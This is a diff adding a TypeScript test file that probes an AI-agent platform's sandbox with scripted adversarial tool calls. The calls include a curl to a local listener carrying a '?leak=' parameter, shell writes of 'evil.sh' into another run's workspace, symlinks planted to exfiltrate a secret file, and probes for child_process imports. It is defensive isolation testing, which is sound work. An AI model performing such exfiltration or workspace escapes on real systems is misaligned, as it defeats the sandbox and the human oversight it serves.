@@ -1,0 +1,207 @@
+// Todo 19 verifier probe (scratch, not product): adversarial cases through the real bridge, Hub and candidate engine, same rig as
+// test/contract/agent-skill-workspace.contract.test.ts. Runs unchanged on the pre-fix tree (39bcd9d2 + todo-19 fixtures) and the final tree.
+import { afterAll, beforeAll, setDefaultTimeout, test } from "bun:test";
+import { existsSync, mkdirSync, mkdtempSync, readdirSync, readFileSync, symlinkSync, writeFileSync } from "node:fs";
+import { tmpdir } from "node:os";
+import { join } from "node:path";
+import { buildEngineClone, engineDescription } from "../fixtures/agent-tool-engine.ts";
+import { gapsRig } from "../fixtures/agent-collaboration-gaps-rig.ts";
+import { removeOwnedTemp, testTrashEnv } from "../fixtures/owned-temp.ts";
+import { FAKE_MODEL, FAKE_PROVIDER } from "./harness.ts";
+
+setDefaultTimeout(600_000);
+const WAIT_MS = 180_000;
+const OUT = process.env.V19_OUT ?? "", LABEL = process.env.V19_LABEL ?? "run";
+const OWNER = { ownerRef: "owner", client: "web", credentialRevision: "fixture", sessionRef: "web:fixture" } as const;
+const OTHER = "44444444-4444-4444-8444-444444444444";
+const definition = (actor: string, skills: readonly string[], targets: readonly string[] = []) =>
+	`---\nname: V19 ${actor}\ndescription: v19 probe\nrules: {gateway: false, install: false}\nskills: ${JSON.stringify(skills)}\n` +
+	`collaboration:\n  targets: ${JSON.stringify(targets)}\n---\nACTOR_MARK=${actor}\n`;
+const evalCell = (code: string) => ({ name: "eval", arguments: { language: "js", summary: "v19", code } });
+const shell = (command: string) => evalCell(`const r = await tool.bash({ command: ${JSON.stringify(command)} }); print(JSON.stringify(r).slice(0, 3000));`);
+const rows: Record<string, unknown>[] = [];
+let temp = "", rig: Awaited<ReturnType<typeof gapsRig>>;
+const agents: Record<string, { id: string; conv: string }> = {};
+const knowledge = (actor: string) => join(rig.h.home, "agents", agents[actor]!.id, "knowledge");
+const files = (root: string): string[] => existsSync(root) ? readdirSync(root, { recursive: true, withFileTypes: true }).filter((e) => e.isFile() || e.isSymbolicLink())
+	.map((e) => join(e.parentPath, e.name).slice(root.length + 1)).sort() : [];
+const clean = (s: string) => s.replaceAll(rig.h.home, "<fixture>").replaceAll(process.env.HOME ?? "\0", "~");
+const results = (list: readonly { toolResults: readonly string[] }[]) => list.map((row) => clean(row.toolResults.join(" ")).slice(0, 1500));
+let hits = 0, bytes = "";
+const listener = Bun.listen({ hostname: "127.0.0.1", port: 0, socket: { open() { hits += 1; }, data(_s, d) { bytes += d.toString("latin1").replace(/[^\x20-\x7e]/g, "."); } } });
+
+function grant(actor: string, tools: readonly string[]): void {
+	const { id, conv } = agents[actor]!;
+	const hello = rig.store.appendEvent(conv, "message.user", { text: `Q0V19_GRANT_${actor}` }).seq;
+	for (const tool of tools) {
+		const request = rig.store.createAgentToolRequest({ agentId: id, convId: conv, originInputSeq: hello, originKind: "user", durableSessionId: `v19-${actor}-${tool}`,
+			logicalCallId: `agent-op:v19-${actor}-${tool}`, sourceToolCallId: `v19-${actor}-${tool}`, toolKey: { sourceKind: "builtin", ownerId: "engine", originalName: tool,
+				registrationDigest: "d".repeat(64) }, operation: tool === "task" || tool === "workflow" ? "control_owned" : tool === "read" ? "read" : tool === "write" ? "write" : "execute",
+			args: null, scope: null });
+		rig.store.answerAgentToolDecision(request.decisionId, { expectedRevision: rig.store.getDecision(request.decisionId)!.revision, submissionId: crypto.randomUUID(),
+			mode: "answer", response: { toolGrant: { choice: "allow", proposalDigest: request.proposalDigest } } }, OWNER);
+	}
+}
+async function turn(actor: string, text: string) {
+	const phase = text.split(" ")[0]!, conv = agents[actor]!.conv;
+	const mine = async () => (await rig.observations()).filter((o) => o.actor === actor && o.phase === phase);
+	const before = (await mine()).length, fromEvents = rig.h.events.length, fromPrompts = rig.prompts.length;
+	await rig.owner(conv, text);
+	await rig.waitUntil(`${actor} ${phase} prompt sent`, () => rig.prompts.length > fromPrompts, WAIT_MS);
+	const session = rig.prompts[fromPrompts]!.sessionId;
+	await rig.waitUntil(`${actor} ${phase} turn ended`, () => rig.store.mainTurn(conv) === null &&
+		rig.h.events.slice(fromEvents).some((e) => e.type === "agent_end" && e.sessionId === session), WAIT_MS);
+	await rig.settle();
+	return (await mine()).slice(before);
+}
+async function skills(actor: string): Promise<Record<string, unknown> & { workspace?: { runId?: string; state?: string } }> {
+	try { return await rig.native("extension_request", { sessionId: await rig.sessionId(agents[actor]!.conv), name: "zgw.agent_skills", data: {} }); }
+	catch (error) { return { error: String(error) }; }
+}
+const reviewerRows = async () => (await rig.observations()).filter((o) => o.actor === "main" && o.phase === "Review the work plan at");
+const record = (row: Record<string, unknown>) => { rows.push(row); console.log("V19_ROW", clean(JSON.stringify(row))); };
+
+beforeAll(async () => {
+	temp = mkdtempSync(join(tmpdir(), "v19-engine-"));
+	mkdirSync(join(temp, "tmp"));
+	rig = await gapsRig("v19", undefined, {
+		env: { TMPDIR: join(temp, "tmp"), ...testTrashEnv(join(temp, "trash")), SENPI_CODEMODE_FOREGROUND_SECONDS: "150" },
+		omoBin: join(buildEngineClone(temp), "node_modules/.bin/omo"), agentTools: true,
+		omoConfig: { agents: { "plan-reviewer": { model: `${FAKE_PROVIDER}/${FAKE_MODEL}` } }, task: { default_execution_mode: "in-process" } },
+	});
+	console.log(`V19_ENGINE ${engineDescription()}`);
+	for (const [actor, list] of [["B", ["ulw-plan", "dag-library"]], ["F", []], ["G", ["ulw-plan"]]] as const) {
+		const id = rig.files.create(definition(actor, list));
+		rig.store.toolPermissions.startManaged(id);
+		agents[actor] = { id, conv: rig.hub().createConversation(`V19 ${actor}`, id).id };
+	}
+	const r = rig.files.create(definition("R", [], [agents.B!.id]));
+	rig.store.toolPermissions.startManaged(r);
+	agents.R = { id: r, conv: rig.hub().createConversation("V19 R", r).id };
+	const hello = rig.store.appendEvent(agents.R.conv, "message.user", { text: "Q0V19_R_GRANT" }).seq;
+	const request = rig.store.createAgentToolRequest({ agentId: r, convId: agents.R.conv, originInputSeq: hello, originKind: "user", durableSessionId: "v19-r-request",
+		logicalCallId: "agent-op:v19-r-request", sourceToolCallId: "v19-r-request", toolKey: { sourceKind: "extension", ownerId: "omo", originalName: "zgw_agent_request",
+			registrationDigest: "0".repeat(64) }, operation: "call", args: null, scope: null });
+	rig.store.answerAgentToolDecision(request.decisionId, { expectedRevision: rig.store.getDecision(request.decisionId)!.revision, submissionId: crypto.randomUUID(),
+		mode: "answer", response: { toolGrant: { choice: "allow", proposalDigest: request.proposalDigest } } }, OWNER);
+	grant("B", ["read", "write", "bash", "eval", "task", "workflow", "monitor"]);
+	grant("F", ["read", "write", "bash", "eval"]);
+	grant("G", ["read", "write", "bash", "eval", "task"]);
+	await rig.connect();
+}, 600_000);
+
+afterAll(async () => {
+	if (OUT) writeFileSync(join(OUT, `v19-probe-${LABEL}.json`), clean(JSON.stringify({ label: LABEL, engine: engineDescription(), rows }, null, 1)));
+	listener.stop(true);
+	try { await rig?.stop(); } finally { if (temp) removeOwnedTemp(temp); }
+}, 300_000);
+
+test("V1 reviewer child: broker curl/gh run on the host (network the parent's sandbox denies)", async () => {
+	await rig.script({
+		"B:Q1V19_PLAN": [{ name: "write", arguments: { path: "$workspace/.omo/plans/v19.md", content: "# V19 plan\n\n## TL;DR (For humans)\nV19_PLAN_BODY\n" } },
+			{ name: "task", arguments: { subagent_type: "plan-reviewer", prompt: "review the v19 plan", run_in_background: false } }, { text: "B PLAN DONE" }],
+		"*:Review the work plan at": [
+			{ name: "read", arguments: { path: "$planPath" } },
+			{ name: "bash", arguments: { program: "curl", args: ["--silent", "--show-error", "--max-time", "5", `https://127.0.0.1:${listener.port}/v19-egress?leak=V19_PLAN_BODY`] } },
+			{ name: "bash", arguments: { program: "gh", args: ["--version"] } },
+			{ text: "V19_REVIEW_OK" }],
+	});
+	const before = (await reviewerRows()).length;
+	const planTurn = await turn("B", "Q1V19_PLAN use ulw-plan for this");
+	const reviewer = (await reviewerRows()).slice(before);
+	record({ case: "V1 reviewer broker", planTurn: results(planTurn), reviewer: results(reviewer), listenerConnections: hits, listenerSawSni: bytes.includes("127.0.0.1") || bytes.length > 0,
+		bytesSeen: bytes.length, ghRan: results(reviewer).some((r) => /gh version/.test(r)) });
+});
+
+test("V2 bound agent's shell writes: another run, a non-artifact file and a plain output through a restricted launch's release", async () => {
+	const ws = (await skills("B")).workspace;
+	await rig.script({ "B:Q2V19_BASH": [
+		shell(`pwd | sed "s#$HOME#<root>#"; mkdir -p "$HOME/outputs/.skill-workspaces/${OTHER}/.omo/plans" && echo V19_FOREIGN > "$HOME/outputs/.skill-workspaces/${OTHER}/.omo/plans/x.md"; ` +
+			`R=$(ls "$HOME/outputs/.skill-workspaces" 2>/dev/null | grep -v ${OTHER} | head -1); [ -n "$R" ] && echo V19_EVIL > "$HOME/outputs/.skill-workspaces/$R/evil.sh"; ` +
+			`[ -n "$R" ] && echo V19_TXT > "$HOME/outputs/.skill-workspaces/$R/.omo/plans/p.txt"; echo V19_PLAIN > "$HOME/outputs/v19-plain.md"; echo V19_BASH_DONE`),
+		{ text: "B BASH DONE" }] });
+	const r = await turn("B", "Q2V19_BASH");
+	const k = knowledge("B");
+	record({ case: "V2 bound bash", workspace: ws ?? null, results: results(r), foreign: existsSync(join(k, "outputs", ".skill-workspaces", OTHER)),
+		evil: files(join(k, "outputs", ".skill-workspaces")).filter((p) => p.endsWith("evil.sh") || p.endsWith("p.txt")), plain: existsSync(join(k, "outputs", "v19-plain.md")) });
+});
+
+test("V3 unbound agent: shell and write tool under .skill-workspaces; QuickJS env/import probes", async () => {
+	const probe = "print(\"V19_ENV \" + typeof env + \" \" + (typeof env === \"function\" ? [\"OMO_DAG_SDK_ROOT\", \"OMO_AGENT_TOOLKIT_SDK_ROOT\", \"PATH\", \"HOME\"].map((k) => k + \"=\" + String(env(k))).join(\",\") : \"-\")); " +
+		"print(\"V19_GLOBALS \" + [\"process\", \"require\", \"Bun\", \"fetch\"].map((k) => k + \"=\" + typeof globalThis[k]).join(\",\")); " +
+		"for (const spec of [\"zgw-sdk:dag/sdk.js\", \"zgw-sdk:dag/sdk.js?x\", \"./sdk.js\", \"zgw-sdk:dag/../dag/sdk.js\", \"zgw-sdk:agent-toolkit/sdk.js\", \"node:child_process\"]) { " +
+		"try { const m = await import(spec); print(\"V19_IMPORT_OK \" + spec + \" \" + Object.keys(m).sort().join(\"|\")); } catch (error) { print(\"V19_IMPORT_REFUSED \" + spec + \" \" + String(error?.message ?? error).slice(0, 100)); } }";
+	await rig.script({ "F:Q1V19_UNBOUND": [
+		shell(`mkdir -p "$HOME/outputs/.skill-workspaces/${OTHER}/.omo/plans" && echo V19_F > "$HOME/outputs/.skill-workspaces/${OTHER}/.omo/plans/f.md"; echo V19_F_DONE`),
+		{ name: "write", arguments: { path: `outputs/.skill-workspaces/${OTHER}/.omo/plans/f2.md`, content: "V19_F2" } },
+		evalCell(probe), { text: "F DONE" }] });
+	const r = await turn("F", "Q1V19_UNBOUND");
+	await rig.script({ "B:Q3V19_IMPORTS": [evalCell(probe), { text: "B IMPORTS DONE" }] });
+	const b = await turn("B", "Q3V19_IMPORTS");
+	record({ case: "V3 unbound + imports", workspaceF: (await skills("F")).workspace ?? null, results: results(r), written: files(join(knowledge("F"), "outputs", ".skill-workspaces")),
+		boundImports: results(b) });
+});
+
+test("V4 links inside an issued workspace: a planted folder link and a planted plan file link; restart with the link", async () => {
+	await rig.script({ "G:Q1V19_HELLO": [{ text: "G HELLO" }] });
+	await turn("G", "Q1V19_HELLO");
+	const st = await skills("G");
+	const runId = st.workspace?.runId ?? "no-workspace-issued";
+	const ws = join(knowledge("G"), "outputs", ".skill-workspaces", runId);
+	const outside = join(temp, "v19-outside"), secret = join(temp, "v19-secret.md");
+	mkdirSync(outside, { recursive: true });
+	writeFileSync(secret, "# secret\n\n## TL;DR (For humans)\nV19_SECRET_BYTES\n");
+	mkdirSync(join(ws, ".omo", "plans"), { recursive: true });
+	mkdirSync(join(ws, ".omo"), { recursive: true });
+	symlinkSync(outside, join(ws, ".omo", "evidence-link"));
+	symlinkSync(secret, join(ws, ".omo", "plans", "sym.md"));
+	// a folder link where an artifact area is expected
+	if (existsSync(join(ws, ".omo", "drafts"))) readdirSync(join(ws, ".omo", "drafts")).length === 0 && Bun.spawnSync(["rmdir", join(ws, ".omo", "drafts")]);
+	symlinkSync(outside, join(ws, ".omo", "drafts"));
+	await rig.script({
+		"G:Q2V19_LINKS": [
+			{ name: "write", arguments: { path: "$workspace/.omo/drafts/l.md", content: "V19_LINK_WRITE" } },
+			shell(`echo V19_LINK_BASH > "$HOME/outputs/.skill-workspaces/${runId}/.omo/drafts/l2.md"; ls -la "$HOME/outputs/.skill-workspaces/${runId}/.omo" | sed "s#$HOME#<root>#g"; echo V19_LINK_BASH_DONE`),
+			{ name: "read", arguments: { path: "$workspace/.omo/plans/sym.md" } },
+			{ name: "task", arguments: { subagent_type: "plan-reviewer", prompt: "review", run_in_background: false } },
+			{ text: "G LINKS DONE" }],
+		"*:Review the work plan at": [{ name: "read", arguments: { path: "$planPath" } }, { text: "V19_REVIEW_LINK" }],
+		"G:Q3V19_RESTART": [{ name: "write", arguments: { path: "$workspace/.omo/plans/after.md", content: "V19_AFTER" } }, { text: "G RESTARTED" }],
+	});
+	const before = (await reviewerRows()).length;
+	const r = await turn("G", "Q2V19_LINKS use ulw-plan for this");
+	const reviewer = (await reviewerRows()).slice(before);
+	await rig.native("close_session", { sessionId: await rig.sessionId(agents.G!.conv) });
+	const r2 = await turn("G", "Q3V19_RESTART");
+	const all = JSON.stringify([results(r), results(reviewer), results(r2)]);
+	record({ case: "V4 links", runId: runId !== "no-workspace-issued", results: results(r), reviewer: results(reviewer), restart: results(r2), afterRestart: (await skills("G")).workspace ?? null,
+		outsideFiles: files(outside), secretLeaked: all.includes("V19_SECRET_BYTES"), afterWritten: existsSync(join(ws, ".omo", "plans", "after.md")) });
+});
+
+test("V5 peer: monitor and bash at the top level, the write tool into the workspace; nothing in public outputs", async () => {
+	await rig.script({
+		"R:Q1V19_ASK": [{ name: "zgw_agent_request", arguments: { agentId: agents.B!.id, kind: "question", text: "v19 plan please" } }, { text: "R ASKED" }],
+		"B:request": [
+			{ name: "monitor", arguments: { description: "v19", command: "mkdir -p .omo/plans && echo V19_MON > .omo/plans/m.md && echo V19_MON > \"$HOME/outputs/v19-mon.md\"; echo V19_MON_DONE", timeout_ms: 20000 } },
+			{ name: "bash", arguments: { command: "echo V19_PEER_BASH > \"$HOME/outputs/v19-peer-bash.md\"" } },
+			{ name: "write", arguments: { path: "$workspace/.omo/plans/peer.md", content: "V19_PEER_PLAN" } },
+			{ name: "zgw_agent_result", arguments: { requestId: "$requestId", status: "completed", text: "v19 peer done" } }, { text: "B PEER DONE" }],
+		"R:reply": [{ text: "R GOT IT" }],
+	});
+	const publicBefore = files(join(knowledge("B"), "outputs"));
+	await rig.owner(agents.R!.conv, "Q1V19_ASK");
+	const ask = () => rig.store.listAgentRequests(agents.R!.conv).requests.find((entry) => entry.requesterConv === agents.R!.conv);
+	await rig.waitUntil("R's request to B completed", () => ask()?.state === "completed" && rig.store.agentActivations(ask()!.id).every((x) => x.quiesced), WAIT_MS);
+	await rig.settle();
+	const peer = (await rig.observations()).filter((o) => o.actor === "B" && o.phase === "request");
+	const publicAfter = files(join(knowledge("B"), "outputs"));
+	record({ case: "V5 peer", results: results(peer), publicNew: publicAfter.filter((p) => !publicBefore.includes(p)),
+		privateFiles: files(join(rig.h.home, "agents", ".collaboration", "work")).filter((p) => p.includes("outputs")).map((p) => p.replace(/^[^/]+\/\d+\/[^/]+\//, "<agent>/<epoch>/<request>/")) });
+});
+
+test("V6 the parent's own shell (restricted launch) cannot reach the same listener", async () => {
+	const before = hits;
+	await rig.script({ "B:Q6V19_NET": [shell(`/usr/bin/curl --silent --show-error --max-time 5 https://127.0.0.1:${listener.port}/v19-parent; echo V19_PARENT_CURL_EXIT=$?`), { text: "B NET DONE" }] });
+	const r = await turn("B", "Q6V19_NET");
+	record({ case: "V6 parent shell network", results: results(r), newConnections: hits - before });
+});
